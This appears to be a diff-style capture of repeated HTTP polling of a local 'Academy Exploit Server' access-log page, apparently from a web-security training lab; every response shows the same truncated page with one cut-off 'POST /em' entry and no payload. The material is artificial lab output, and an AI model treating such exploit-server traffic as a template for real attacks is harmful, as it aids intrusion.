+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 2683
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:01 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 2744
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:01 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 2805
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:02 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 2866
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:03 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 2927
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:03 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 2988
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:04 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3049
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:04 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3110
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:05 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3171
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:05 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3232
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:06 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3293
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:06 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3354
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:07 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3415
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:07 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3476
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:08 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3537
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:08 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3598
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:09 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3659
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:09 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3720
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:10 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3781
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:10 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3842
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:11 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3903
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:11 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 3964
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:12 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4025
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:12 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4086
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:13 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4147
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:13 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4208
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:14 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4269
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:14 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4330
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:15 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4391
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:15 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4452
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:16 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4513
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:16 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4574
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:17 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4635
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:17 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4696
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:18 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4757
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:18 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4818
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
+.dirty-body{border:1px dashed #666;padding:.4rem;background:#1b1b1b}
+</style></head><body><h2>Exploit server — access log</h2><pre>192.168.240.4  2026-11-20 02:26:50 +0000 "POST /em
+
+>>> GET /log (port 6922, Host: None)
+<<< 200
+Server: Academy Exploit Server Python/3.12.16
+Date: Fri, 20 Nov 2026 02:27:19 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4879
+
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>Exploit server — access log</title><style>
+body{font-family:system-ui,sans-serif;margin:2rem;max-width:60rem;background:#111;color:#eee}
+a{color:#6cf}table{border-collapse:collapse;width:100%}
+td,th{border:1px solid #444;padding:.4rem;vertical-align:top;text-align:left}
+pre{background:#000;color:#0f0;padding:.6rem;white-space:pre-wrap;word-break:break-all}
